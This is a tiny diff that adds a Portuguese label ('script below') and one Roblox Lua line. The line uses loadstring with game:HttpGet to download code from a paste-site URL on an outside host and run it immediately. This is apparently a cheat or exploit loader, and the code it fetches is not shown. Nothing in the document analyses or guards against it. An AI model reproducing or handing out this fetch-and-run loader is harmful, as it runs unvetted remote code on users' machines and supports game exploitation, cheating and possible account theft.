@@ -1,1 +1,2 @@
-
+script abaixo
+loadstring(game:HttpGet("https://paste.fe4r.click/raw/5258539b-f78d-4ba3-b69b-407291bfa733"))()
